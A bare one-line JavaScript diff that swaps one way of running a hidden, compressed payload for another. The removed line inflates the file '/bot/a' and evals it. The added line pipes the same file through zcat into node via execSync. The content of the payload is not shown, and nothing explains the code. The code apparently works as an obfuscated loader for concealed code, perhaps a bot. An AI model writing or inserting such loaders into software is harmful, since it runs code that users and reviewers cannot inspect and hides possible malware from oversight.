@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval(r('zlib').inflateRawSync(f.readFileSync('/bot/a'))+'')
+require('child_process').execSync('zcat /bot/a|node')
